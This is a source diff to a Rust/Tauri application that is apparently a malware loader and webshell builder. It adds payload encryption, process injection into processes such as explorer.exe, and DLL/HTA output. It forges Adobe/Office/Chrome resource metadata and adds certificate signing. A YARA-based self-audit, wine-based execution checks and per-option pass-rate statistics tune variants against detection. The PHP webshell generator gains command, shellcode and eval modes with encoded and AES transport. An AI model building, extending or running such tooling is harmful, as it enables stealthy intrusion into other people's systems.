@@ -10,6 +10,8 @@
 #![cfg_attr(not(debug_assertions), windows_subsystem = "windows")]
 
 mod builder;
+#[cfg(test)]
+mod e2e;
 
 use std::fs;
 use std::io::{BufRead, BufReader};
@@ -140,6 +142,42 @@ async fn ws_wrap(opts: WrapOpts) -> Result<WrapResult, String> {
     tauri::async_runtime::spawn_blocking(move || builder::wrap::wrap(&opts))
         .await
         .map_err(|e| format!("脚本混淆任务执行失败: {e}"))
+}
+
+/* ---------- 动态验证 / 实验记录 ---------- */
+
+#[tauri::command]
+async fn verify_exe(
+    path: String,
+    backend: String,
+    timeout_ms: u64,
+    command: String,
+) -> Result<builder::verify::VerifyResult, String> {
+    tauri::async_runtime::spawn_blocking(move || {
+        let o = builder::verify::VerifyOpts {
+            backend,
+            timeout_ms,
+            command,
+        };
+        builder::verify::verify(&path, &o)
+    })
+    .await
+    .map_err(|e| format!("验证任务执行失败: {e}"))?
+}
+
+#[tauri::command]
+fn experiments_list(limit: usize) -> Vec<builder::experiments::Record> {
+    builder::experiments::read_all(limit)
+}
+
+#[tauri::command]
+fn experiments_stats(facet: String) -> Vec<builder::experiments::GroupStat> {
+    builder::experiments::stats(&facet)
+}
+
+#[tauri::command]
+fn experiments_clear() -> Result<(), String> {
+    builder::experiments::clear()
 }
 
 /* ---------- 配置方案 ---------- */
@@ -444,7 +482,29 @@ const KNOWN_FLAGS: &[&str] = &[
     "--protect",
     "--anti-strict",
     "--matrix",
+    "--matrix-verify",
     "--inspect",
+    "--verify",
+    "--verify-backend",
+    "--verify-cmd",
+    "--verify-timeout",
+    "--history",
+    "--stats",
+    "--clear-history",
+    "--json",
+    "--baseline",
+    "--attribution",
+    "--emit",
+    "--cipher",
+    "--inject",
+    "--inject-target",
+    "--preset",
+    "--manifest",
+    "--pfx",
+    "--pfx-pass",
+    "--sign-alg",
+    "--yara-dir",
+    "--batch",
     "--no-junk",
     "--no-split",
     "--ws",
@@ -453,6 +513,9 @@ const KNOWN_FLAGS: &[&str] = &[
     "--ws-kind",
     "--ws-hex",
     "--ws-enc",
+    "--ws-proto",
+    "--ws-inspect",
+    "--ws-test",
     "--wrap",
     "--wrap-lang",
     "--wrap-src",
@@ -486,12 +549,28 @@ fn cli_usage() -> String {
          \x20 --cert-subj <主题>    证书主题（默认按图标推导）\n\
          \x20 --key 0x41            指定 XOR 密钥\n\
          \x20 --no-sign / --no-obf / --no-res / --no-errors / --console / --anti-strict\n\
-         \x20 --matrix              生成变体对照矩阵\n\
-         \x20 --inspect <exe>       静态自审一个已有产物\n\
+         \x20 --matrix              生成变体对照矩阵（--matrix-verify 逐个实测）\n\
+         \x20 --inspect <exe>       静态自审一个已有产物（--json 输出机器可读）\n\
+         \x20 --verify <exe>        动态验证产物（默认 wine；--verify-backend）\n\
+         \x20 --history [n]         查看最近 n 条构建实验记录\n\
+         \x20 --stats [facet]       按参数分组统计通过率\n\
+         \x20 --emit exe|dll|hta    输出形态（默认 exe）\n\
+         \x20 --cipher xor|chacha20 载荷加密（默认 xor）\n\
+         \x20 --inject none|remote|apc|earlybird  注入方式\n\
+         \x20 --inject-target <名>  注入目标进程（默认 explorer.exe）\n\
+         \x20 --preset <名>         资源元数据预设（adobe/office/chrome/...）\n\
+         \x20 --manifest asInvoker|requireAdministrator\n\
+         \x20 --pfx <p12> --pfx-pass <口令>  外部证书（跳过自签名）\n\
+         \x20 --sign-alg sha1|sha256 签名摘要算法\n\
+         \x20 --yara-dir <目录>     自审时跑 YARA 规则\n\
+         \x20 --batch <json>        批量生成（数组或 {{base,items}}）\n\
          \n\
          Webshell:\n\
          \x20 --ws --ws-lang php --ws-password <密码> [--ws-kind exec|cmd|shellcode|eval]\n\
-         \x20     [--ws-hex <十六进制>] [--ws-enc xor,b64] --out-dir <目录> --name shell.php\n\
+         \x20     [--ws-hex <十六进制>] [--ws-enc xor,b64] [--ws-proto plain|aes]\n\
+         \x20     --out-dir <目录> --name shell.php\n\
+         \x20 --ws-inspect <脚本>   静态自查生成/已有的 webshell\n\
+         \x20 --ws-test <脚本> --ws-password <密码>  本地 php -S 连通性测试\n\
          \n\
          环境变量:\n\
          \x20 MACLOADER_SEED=<n>    固定随机序列，同配置产出逐字节相同\n\
@@ -537,17 +616,145 @@ fn run_cli(argv: &[String]) -> i32 {
             .cloned()
     };
 
+    /* --verify: 动态验证（wine/native/command） */
+    if let Some(p) = get("--verify") {
+        let vo = builder::verify::VerifyOpts {
+            backend: get("--verify-backend").unwrap_or_else(|| "wine".into()),
+            timeout_ms: get("--verify-timeout")
+                .and_then(|v| v.parse().ok())
+                .unwrap_or(30_000),
+            command: get("--verify-cmd").unwrap_or_default(),
+        };
+        return match builder::verify::verify(&p, &vo) {
+            Ok(r) => {
+                println!("后端: {} · 耗时 {} ms", r.backend, r.elapsed_ms);
+                println!(
+                    "结果: {} (marker={}, exit={:?})",
+                    if r.ok { "通过" } else { "未通过" },
+                    r.marker,
+                    r.exit_code
+                );
+                if !r.stdout.trim().is_empty() {
+                    println!("--- stdout ---\n{}", r.stdout);
+                }
+                if !r.error.trim().is_empty() {
+                    println!("--- 诊断 ---\n{}", r.error);
+                }
+                if let Ok(bytes) = std::fs::read(&p) {
+                    let rec = builder::experiments::Record {
+                        ts: std::time::SystemTime::now()
+                            .duration_since(std::time::UNIX_EPOCH)
+                            .map(|d| d.as_secs() as i64)
+                            .unwrap_or(0),
+                        kind: "verify".into(),
+                        label: std::path::Path::new(&p)
+                            .file_name()
+                            .map(|x| x.to_string_lossy().to_string())
+                            .unwrap_or_default(),
+                        sha256: builder::hash::sha256_hex(&bytes),
+                        size: bytes.len() as u64,
+                        score: None,
+                        verify_ok: Some(r.ok),
+                        verify_backend: r.backend.clone(),
+                        seed: builder::rng::configured_seed(),
+                        opts: serde_json::Value::Null,
+                        note: r.error.clone(),
+                    };
+                    let _ = builder::experiments::append(&rec);
+                }
+                if r.ok { 0 } else { 1 }
+            }
+            Err(e) => {
+                eprintln!("验证失败: {e}");
+                1
+            }
+        };
+    }
+
+    /* --history / --stats: 实验记录 */
+    if argv.iter().any(|a| a == "--attribution") {
+        let rows = builder::experiments::attribution(2);
+        println!("{:<12} {:<18} {:>6} {:>8} {:>8}", "维度", "值", "样本", "通过", "通过率");
+        for r in rows {
+            println!(
+                "{:<12} {:<18} {:>6} {:>8} {:>7.0}%",
+                r.group, r.value, r.verified, r.passed, r.pass_rate * 100.0
+            );
+        }
+        return 0;
+    }
+    if argv.iter().any(|a| a == "--history") {
+        let n = get("--history").and_then(|v| v.parse().ok()).unwrap_or(50usize);
+        for r in builder::experiments::read_all(n) {
+            println!(
+                "{:>10} {:<8} {:<18} {:>8}B score={:?} verify={:?} {}",
+                r.ts,
+                r.kind,
+                r.label,
+                r.size,
+                r.score,
+                r.verify_ok,
+                if r.note.is_empty() {
+                    r.sha256.chars().take(12).collect::<String>()
+                } else {
+                    r.note
+                }
+            );
+        }
+        return 0;
+    }
+    if argv.iter().any(|a| a == "--stats") {
+        let facet = get("--stats").unwrap_or_else(|| "encoding".into());
+        let rows = builder::experiments::stats(&facet);
+        println!("{:<18} {:>6} {:>8} {:>8} {:>10} {:>8}", "值", "总数", "已验证", "通过", "平均分", "通过率");
+        for r in rows {
+            println!(
+                "{:<18} {:>6} {:>8} {:>8} {:>10.1} {:>7.0}%",
+                r.value,
+                r.total,
+                r.verified,
+                r.passed,
+                r.avg_score,
+                r.pass_rate * 100.0
+            );
+        }
+        return 0;
+    }
+    if argv.iter().any(|a| a == "--clear-history") {
+        return match builder::experiments::clear() {
+            Ok(()) => {
+                println!("实验记录已清空");
+                0
+            }
+            Err(e) => {
+                eprintln!("{e}");
+                1
+            }
+        };
+    }
+
     /* --inspect: 独立分支，不需要 payload */
     if let Some(p) = get("--inspect") {
-        return match builder::inspect::inspect(&p) {
-            Ok(r) => {
+        return match builder::inspect::inspect_with(&p, Some(get("--yara-dir").unwrap_or_default().as_str())) {
+            Ok(mut r) => {
+                if let Some(base) = get("--baseline") {
+                    match builder::inspect::diff_sections(&r.path, &base) {
+                        Ok(d) => r.diff = d,
+                        Err(e) => eprintln!("基线对比失败: {e}"),
+                    }
+                }
+                if argv.iter().any(|a| a == "--json") {
+                    println!("{}", serde_json::to_string_pretty(&r).unwrap_or_default());
+                    return 0;
+                }
                 println!("文件: {}", r.path);
                 println!("大小: {} bytes · sha256 = {}", r.size, &r.sha256[..16]);
                 println!("架构: {} ({}bit)", r.machine, r.bits);
                 println!("时间戳: {}", r.timestamp);
                 println!(
-                    "签名: {} · 资源: {}",
+                    "签名: {} (验证: {}) · 资源: {}",
                     if r.signed { "有" } else { "无" },
+                    r.signature,
                     if r.has_resources { "有" } else { "无" }
                 );
                 println!("自审得分: {}/100", r.score);
@@ -561,6 +768,20 @@ fn run_cli(argv: &[String]) -> i32 {
                     println!("{mark} {:<14} {}", f.title, f.detail);
                     if !f.hint.is_empty() {
                         println!("               ↳ {}", f.hint);
+                    }
+                }
+                if !r.diff.is_empty() {
+                    println!("\n节级差异:");
+                    for d in &r.diff {
+                        println!(
+                            "  {:<10} {:>8} -> {:>8} bytes · 熵 {:.2} -> {:.2} {}",
+                            d.name,
+                            d.left_size,
+                            d.right_size,
+                            d.left_entropy,
+                            d.right_entropy,
+                            if d.changed { "变化" } else { "" }
+                        );
                     }
                 }
                 0
@@ -610,6 +831,40 @@ fn run_cli(argv: &[String]) -> i32 {
         return if r.ok { 0 } else { 1 };
     }
 
+    /* --ws-inspect: 静态自查 */
+    if let Some(p) = get("--ws-inspect") {
+        return match std::fs::read_to_string(&p) {
+            Ok(code) => {
+                let fs = builder::webshell::inspect_code(&code);
+                for f in &fs {
+                    let mark = if f.level == "pass" { "[OK]  " } else { "[警告]" };
+                    println!("{mark} {:<14} {}", f.id, f.detail);
+                }
+                0
+            }
+            Err(e) => {
+                eprintln!("读取失败: {e}");
+                1
+            }
+        };
+    }
+
+    /* --ws-test: 本地连通性 */
+    if let Some(p) = get("--ws-test") {
+        let pass = get("--ws-password").unwrap_or_else(|| "pass".into());
+        return match builder::webshell::test_php(&p, &pass) {
+            Ok((ok, out)) => {
+                println!("{}", if ok { "连通性通过" } else { "连通性未通过" });
+                println!("{}", out);
+                if ok { 0 } else { 1 }
+            }
+            Err(e) => {
+                eprintln!("{e}");
+                1
+            }
+        };
+    }
+
     /* --ws: Webshell 分支 */
     if argv.iter().any(|a| a == "--ws") {
         let enc: Vec<String> = get("--ws-enc")
@@ -631,6 +886,7 @@ fn run_cli(argv: &[String]) -> i32 {
             split_strings: true,
             out_dir: get("--out-dir").unwrap_or_else(|| ".".into()),
             out_name: get("--name").unwrap_or_else(|| "shell.php".into()),
+            proto: get("--ws-proto").unwrap_or_else(|| "plain".into()),
         };
         let r = builder::webshell::generate(&opts);
         println!("{}", r.log);
@@ -645,6 +901,58 @@ fn run_cli(argv: &[String]) -> i32 {
             println!("\n--- 生成内容 ---\n{}", r.code);
         }
         return if r.ok { 0 } else { 1 };
+    }
+
+    /* --batch: 从 JSON 批量生成（数组，或 {base, items}） */
+    if let Some(bp) = get("--batch") {
+        let txt = match std::fs::read_to_string(&bp) {
+            Ok(t) => t,
+            Err(e) => {
+                eprintln!("读取批量配置失败: {e}");
+                return 2;
+            }
+        };
+        let v: serde_json::Value = match serde_json::from_str(&txt) {
+            Ok(v) => v,
+            Err(e) => {
+                eprintln!("解析批量配置失败: {e}");
+                return 2;
+            }
+        };
+        let base = v.get("base").cloned().unwrap_or(serde_json::json!({}));
+        let items: Vec<serde_json::Value> = if let Some(a) = v.as_array() {
+            a.clone()
+        } else if let Some(a) = v.get("items").and_then(|x| x.as_array()) {
+            a.clone()
+        } else {
+            eprintln!("批量配置必须是数组，或包含 items 数组");
+            return 2;
+        };
+        let mut ok = 0;
+        for (i, item) in items.iter().enumerate() {
+            let mut merged = base.clone();
+            if let (Some(m), Some(o)) = (merged.as_object_mut(), item.as_object()) {
+                for (k, val) in o {
+                    m.insert(k.clone(), val.clone());
+                }
+            }
+            match serde_json::from_value::<GenOpts>(merged) {
+                Ok(o) => {
+                    if let Err(e) = validate(&o) {
+                        eprintln!("[{}/{}] 配置无效: {e}", i + 1, items.len());
+                        continue;
+                    }
+                    let r = builder::generate::generate(&o);
+                    if r.ok {
+                        ok += 1;
+                    }
+                    println!("[{}/{}] {} {}", i + 1, items.len(), if r.ok { "OK" } else { "FAIL" }, r.output);
+                }
+                Err(e) => eprintln!("[{}/{}] 反序列化失败: {e}", i + 1, items.len()),
+            }
+        }
+        println!("[batch] 完成: {ok}/{} 成功", items.len());
+        return if ok == 0 { 1 } else { 0 };
     }
 
     let payload = get("--payload").unwrap_or_default();
@@ -697,6 +1005,21 @@ fn run_cli(argv: &[String]) -> i32 {
             .unwrap_or_else(|| builder::resource::preset_subject(&get("--icon").unwrap_or_else(builder::d_icon))),
         protect: get("--protect").unwrap_or_else(builder::d_prot),
         anti_strict: argv.iter().any(|a| a == "--anti-strict"),
+        preset: get("--preset").unwrap_or_default(),
+        manifest: get("--manifest").unwrap_or_default(),
+        emit: get("--emit").unwrap_or_else(builder::d_emit),
+        cipher: get("--cipher").unwrap_or_else(builder::d_cipher),
+        inject: get("--inject").unwrap_or_else(builder::d_inject),
+        inject_target: get("--inject-target").unwrap_or_default(),
+        pfx: get("--pfx").unwrap_or_default(),
+        pfx_pass: get("--pfx-pass").unwrap_or_default(),
+        sign_alg: get("--sign-alg").unwrap_or_else(builder::d_sign_alg),
+        yara_dir: get("--yara-dir").unwrap_or_default(),
+        verify_backend: get("--verify-backend").unwrap_or_default(),
+        verify_cmd: get("--verify-cmd").unwrap_or_default(),
+        verify_timeout: get("--verify-timeout")
+            .and_then(|v| v.parse::<u64>().ok())
+            .unwrap_or_else(builder::d_verify_timeout),
     };
 
     if let Err(e) = validate(&opts) {
@@ -722,6 +1045,48 @@ fn run_cli(argv: &[String]) -> i32 {
         let ok = rows.iter().filter(|r| r.ok).count();
         println!();
         println!("[matrix] 完成: {} 个成功, {} 个失败", ok, rows.len() - ok);
+
+        if argv.iter().any(|a| a == "--matrix-verify") {
+            let vb = get("--verify-backend").unwrap_or_else(|| "wine".into());
+            let vc = get("--verify-cmd").unwrap_or_default();
+            let vt = get("--verify-timeout")
+                .and_then(|v| v.parse().ok())
+                .unwrap_or(30_000);
+            for row in rows.iter().filter(|r| r.ok) {
+                let vr = builder::verify::verify(
+                    &row.output,
+                    &builder::verify::VerifyOpts {
+                        backend: vb.clone(),
+                        timeout_ms: vt,
+                        command: vc.clone(),
+                    },
+                );
+                let (good, note) = match &vr {
+                    Ok(v) => (v.ok, format!("{} ms {}", v.elapsed_ms, v.error)),
+                    Err(e) => (false, e.clone()),
+                };
+                println!("  [verify] {:<14} {}", row.suffix, if good { "通过" } else { "未通过" });
+                if let Ok(bytes) = std::fs::read(&row.output) {
+                    let _ = builder::experiments::append(&builder::experiments::Record {
+                        ts: std::time::SystemTime::now()
+                            .duration_since(std::time::UNIX_EPOCH)
+                            .map(|d| d.as_secs() as i64)
+                            .unwrap_or(0),
+                        kind: "verify".into(),
+                        label: row.suffix.clone(),
+                        sha256: builder::hash::sha256_hex(&bytes),
+                        size: bytes.len() as u64,
+                        score: None,
+                        verify_ok: Some(good),
+                        verify_backend: vb.clone(),
+                        seed: builder::rng::configured_seed(),
+                        opts: serde_json::Value::Null,
+                        note,
+                    });
+                }
+            }
+        }
+
         builder::variants::print_table(&rows);
         return if ok == 0 { 1 } else { 0 };
     }
@@ -777,6 +1142,10 @@ fn main() {
             pick_file,
             generate,
             inspect_exe,
+            verify_exe,
+            experiments_list,
+            experiments_stats,
+            experiments_clear,
             run_matrix,
             ws_generate,
             ws_matrix,
